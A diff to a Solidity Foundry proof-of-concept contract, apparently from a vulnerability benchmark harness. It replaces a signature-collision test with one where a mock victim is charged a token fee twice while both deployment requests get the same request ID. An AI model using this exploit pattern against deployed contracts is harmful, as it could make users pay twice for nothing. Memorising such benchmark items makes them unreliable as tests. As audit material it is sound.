@@ -2,42 +2,47 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_205_L01_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
+        _impact("cond_specific_timing", 1);
 
-        bytes32 pid = keccak256("collision-project");
-        string memory proposal = "base64Proposal";
-        string memory url1 = "https://server1.example";
-        string memory url2 = "https://server2.example";
+        address victim = address(0xBEEF);
 
-        (bytes memory sig1, ) = generateSignature(pid, proposal, url1);
-        (bytes memory sig2, ) = generateSignature(pid, proposal, url2);
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
 
-        address relayer = address(0xBEEF);
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        vm.startPrank(relayer);
-        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url1, sig1);
-        bool secondOk = _submitSecond(pid, proposal, url2, sig2, req1);
-        vm.stopPrank();
+        _victim(victim);
+        _protocol(address(blueprint));
 
-        assertTrue(secondOk, "second signed request blocked; no collision");
-    }
+        string memory proposal = "proposal";
+        string memory url1 = "https://a";
+        string memory url2 = "https://b";
 
-    function _submitSecond(
-        bytes32 pid,
-        string memory proposal,
-        string memory url,
-        bytes memory sig,
-        bytes32 req1
-    ) private returns (bool) {
-        try blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url, sig) returns (bytes32 req2) {
-            assertEq(req1, req2, "request IDs did not collide");
-            return true;
-        } catch {
-            return false;
-        }
+        vm.prank(victim);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(projectId, proposal, url1);
+        require(req1 != bytes32(0), "first request failed");
+        assertEq(mockToken.balanceOf(victim), 900e18, "first fee not charged");
+
+        vm.prank(victim);
+        (bool ok2, bytes memory ret2) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createProjectIDAndDeploymentRequest(bytes32,string,string)",
+                projectId,
+                proposal,
+                url2
+            )
+        );
+        assertTrue(ok2, "second request should succeed (vulnerability absent)");
+
+        bytes32 req2 = abi.decode(ret2, (bytes32));
+        assertEq(req2, req1, "request id should collide");
+        assertEq(mockToken.balanceOf(victim), 800e18, "second fee not charged");
     }
 }
